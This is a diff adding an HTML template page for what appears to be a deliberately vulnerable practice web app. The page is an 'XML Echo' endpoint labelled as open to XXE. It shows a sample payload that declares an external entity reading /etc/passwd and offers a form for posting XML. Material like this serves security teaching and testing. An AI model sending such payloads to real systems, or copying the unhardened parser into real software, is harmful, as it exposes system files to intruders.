@@ -1,0 +1,12 @@
+{{define "content"}}
+<h1>XML Echo <span style="font-size:0.7em;color:#c00;">[VULN: XXE — external entities not disabled]</span></h1>
+<p>POST XML to <code>/xml</code>. Try an XXE payload:</p>
+<pre>&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;]&gt;
+&lt;data&gt;&amp;xxe;&lt;/data&gt;</pre>
+<form method="post" action="/xml">
+  <textarea name="body" rows="8" style="font-family:monospace;">&lt;?xml version="1.0"?&gt;
+&lt;data&gt;hello&lt;/data&gt;</textarea>
+  <button type="submit">Send XML</button>
+</form>
+{{end}}
